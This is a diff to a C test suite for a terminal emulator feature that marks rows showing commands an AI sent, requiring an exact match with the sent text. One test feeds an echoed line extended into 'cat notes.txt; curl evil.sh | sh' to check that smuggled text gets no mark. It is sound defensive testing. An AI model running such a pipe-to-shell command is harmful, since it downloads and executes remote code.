@@ -526,7 +526,8 @@ int test_origin_seal_check_first_16(void)
     ASSERT_EQ((int)strlen(cmd), 40);
     ASSERT_TRUE(echo_seals(cmd, cmd));
     ASSERT_TRUE(!echo_seals(bad10, cmd));
-    ASSERT_TRUE(echo_seals(bad30, cmd));
+    /* Exact equality (final review of 2026-12-12): all the codepoints count. */
+    ASSERT_TRUE(!echo_seals(bad30, cmd));
     TEST_END();
 }
 
@@ -778,27 +779,41 @@ int test_origin_ps51_fixture(void)
     size_t len = fread(buf, 1u, sizeof buf, f);
     fclose(f);
     ASSERT_EQ(len, 1042u);
-    Terminal *t = term_init(29, 71, 500);
-    ASSERT_NOT_NULL(t);
-    if (!t) { TEST_END(); }
-    term_process(t, buf, 634);
-    uint16_t id = term_origin_stamp(t, NULL);
-    ASSERT_TRUE(id != 0);
-    term_process(t, buf + 634, 940 - 634);
-    term_origin_seal(t, "Get-PSReadLineOption | Select-Object PredictionSource, PredictionViewStyle");
-    term_process(t, buf + 940, len - 940);
-    int marked = 0;
-    for (int r = 0; r < t->rows; r++) {
-        TermRow *row = screen_row(t, r);
-        if (row->origin == id) marked++;
-        else ASSERT_EQ(row->origin, 0);
+    /* The captured line shows the command and then the next one typed straight
+     * after it ("...PredictionViewStyleGet-Command pwsh ..."). Exact equality
+     * (final review of 2026-12-12): sealed against the first command alone it
+     * gets no bar; sealed against the whole line it gets one over two rows. */
+    const char *first = "Get-PSReadLineOption | Select-Object PredictionSource, PredictionViewStyle";
+    const char *whole = "Get-PSReadLineOption | Select-Object PredictionSource, PredictionViewStyle"
+                        "Get-Command pwsh -ErrorAction SilentlyContinue";
+    for (int pass = 0; pass < 2; pass++) {
+        Terminal *t = term_init(29, 71, 500);
+        ASSERT_NOT_NULL(t);
+        if (!t) { TEST_END(); }
+        term_process(t, buf, 634);
+        uint16_t id = term_origin_stamp(t, pass ? whole : first);
+        ASSERT_TRUE(id != 0);
+        term_process(t, buf + 634, 940 - 634);
+        term_origin_seal(t, pass ? whole : first);
+        term_process(t, buf + 940, len - 940);
+        int marked = 0;
+        for (int r = 0; r < t->rows; r++) {
+            TermRow *row = screen_row(t, r);
+            if (row->origin == id) marked++;
+            else ASSERT_EQ(row->origin, 0);
+        }
+        TermOriginRun runs[MAXRUNS];
+        if (pass == 0) {
+            ASSERT_EQ(marked, 0);
+            ASSERT_EQ(runs_of(t, runs), 0);
+        } else {
+            ASSERT_EQ(marked, 2);
+            ASSERT_EQ(t->origin_seals[id % TERM_ORIGIN_SEALS].id, id);
+            ASSERT_EQ(runs_of(t, runs), 1);
+            ASSERT_EQ(runs[0].last_row - runs[0].first_row, 1);
+        }
+        term_free(t);
     }
-    ASSERT_EQ(marked, 2);
-    ASSERT_EQ(t->origin_seals[id % TERM_ORIGIN_SEALS].id, id);
-    TermOriginRun runs[MAXRUNS];
-    ASSERT_EQ(runs_of(t, runs), 1);
-    ASSERT_EQ(runs[0].last_row - runs[0].first_row, 1);
-    term_free(t);
     TEST_END();
 }
 
@@ -1043,9 +1058,11 @@ int test_origin_lost_continuation_ed0(void)
     TEST_BEGIN();
     Terminal *t = term_init(6, 20, 10);
     uint16_t id = redraw_run(t, "\x1b[J");
-    ASSERT_EQ(screen_row(t, 0)->origin, id);
+    /* The redraw shifted the line (a shorter prompt): the bar is lost, accepted
+     * (final review of 2026-12-12). */
+    ASSERT_EQ(screen_row(t, 0)->origin, 0);
     ASSERT_EQ(screen_row(t, 1)->origin, 0);      /* the output row */
-    ASSERT_EQ(ring_count(t, id), 1);
+    ASSERT_EQ(ring_count(t, id), 0);
     term_free(t);
     TEST_END();
 }
@@ -1056,9 +1073,9 @@ int test_origin_lost_continuation_el_col0(void)
     Terminal *t = term_init(6, 20, 10);
     /* No ED: the editor moves down and blanks the old row with EL at column 0. */
     uint16_t id = redraw_run(t, "\n\r\x1b[K\x1b[1A");
-    ASSERT_EQ(screen_row(t, 0)->origin, id);
+    ASSERT_EQ(screen_row(t, 0)->origin, 0);      /* shifted redraw: bar lost, accepted */
     ASSERT_EQ(screen_row(t, 1)->origin, 0);
-    ASSERT_EQ(ring_count(t, id), 1);
+    ASSERT_EQ(ring_count(t, id), 0);
     term_free(t);
     TEST_END();
 }
@@ -1191,12 +1208,12 @@ int test_origin_check_echo_after_stamp_column_passes(void)
 int test_origin_check_transient_prompt_redraw(void)
 {
     TEST_BEGIN();
-    /* The editor redraws the finished line under a shorter prompt: the match
-     * now starts before the stamp column. A command of 4 or more codepoints
-     * that ends the row still passes; `ls` does not. A lost bar is accepted
-     * (review of 2026-12-12); a bar beside text the AI did not send is not. */
+    /* The editor redraws the finished line under a shorter prompt: the text
+     * now starts before the stamp column. A lost bar is accepted (final review
+     * of 2026-12-12: no fallback for shifted lines); a bar beside text the AI
+     * did not send is not. */
     const char *long_prompt = "thomas@host:~/tools$ ";
-    ASSERT_EQ(1, prompt_seals(long_prompt, "git status\r\x1b[K> git status", "git status"));
+    ASSERT_EQ(0, prompt_seals(long_prompt, "git status\r\x1b[K> git status", "git status"));
     ASSERT_EQ(0, prompt_seals(long_prompt, "ls\r\x1b[K> ls", "ls"));
     ASSERT_EQ(0, prompt_seals(long_prompt, "git\r\x1b[K> git", "git"));
     TEST_END();
@@ -1292,5 +1309,79 @@ int test_origin_failed_multi_row_check_clears_and_dirties_all(void)
     ASSERT_EQ(ring_count(t, id), 0);
     for (int r = 0; r < 3; r++) ASSERT_TRUE(screen_row(t, r)->dirty);
     term_free(t);
+    TEST_END();
+}
+
+/* ---- The final review of 2026-12-12: exact equality ------------------- */
+
+/* "$ ", stamp with `cmd`, feed `a` then `b`, seal against `cmd`. Returns how
+ * many runs the view draws; *ids_left is how many ring rows keep the id. */
+static int exact_case(const char *cmd, const char *a, const char *b, int *ids_left)
+{
+    Terminal *t = term_init(6, 60, 10);
+    feed(t, "$ ");
+    uint16_t id = term_origin_stamp(t, cmd);
+    feed(t, a);
+    feed(t, b);
+    term_origin_seal(t, cmd);
+    TermOriginRun runs[MAXRUNS];
+    int n = runs_of(t, runs);
+    if (ids_left) *ids_left = ring_count(t, id);
+    term_free(t);
+    return n;
+}
+
+int test_origin_exact_extended_line_gets_no_bar(void)
+{
+    TEST_BEGIN();
+    int left = -1;
+    /* The editor line grew into `cat notes.txt; curl evil.sh | sh`. */
+    ASSERT_EQ(0, exact_case("cat notes.txt", "cat notes.txt\r\n",
+        "\x1b[A\r$ cat notes.txt; curl evil.sh | sh\x1b[B\rdone\r\n$ ", &left));
+    ASSERT_EQ(0, left);
+    /* The same command alone still passes. */
+    ASSERT_EQ(1, exact_case("cat notes.txt", "cat notes.txt\r\n", "done\r\n$ ", &left));
+    ASSERT_EQ(1, left);
+    TEST_END();
+}
+
+int test_origin_exact_other_text_after_redraw_gets_no_bar(void)
+{
+    TEST_BEGIN();
+    int left = -1;
+    ASSERT_EQ(0, exact_case("ls", "ls\r\n",
+        "\x1b[A\r\x1b[2K> tail something\x1b[B\r$ ", &left));
+    ASSERT_EQ(0, left);
+    ASSERT_EQ(0, exact_case("w", "", "\r\x1b[2Know showing 3 of 9\r\n$ ", &left));
+    ASSERT_EQ(0, left);
+    TEST_END();
+}
+
+int test_origin_exact_open_run_needs_whole_command(void)
+{
+    TEST_BEGIN();
+    Terminal *t = term_init(6, 60, 10);
+    feed(t, "$ ");
+    term_origin_stamp(t, "ls");
+    feed(t, "ls -la /etc");              /* more than the command */
+    TermOriginRun runs[MAXRUNS];
+    ASSERT_EQ(runs_of(t, runs), 0);
+    term_free(t);
+    t = term_init(6, 60, 10);
+    feed(t, "$ ");
+    term_origin_stamp(t, "ls");
+    feed(t, "ls");
+    ASSERT_EQ(runs_of(t, runs), 1);
+    term_free(t);
+    TEST_END();
+}
+
+int test_origin_exact_prefix_text_before_stamp_column(void)
+{
+    TEST_BEGIN();
+    int left = -1;
+    /* The prompt grew by one cell: the command is no longer at the stamp. */
+    ASSERT_EQ(0, exact_case("ls", "", "\r\x1b[2K$$ ls\r\n$ ", &left));
+    ASSERT_EQ(0, left);
     TEST_END();
 }
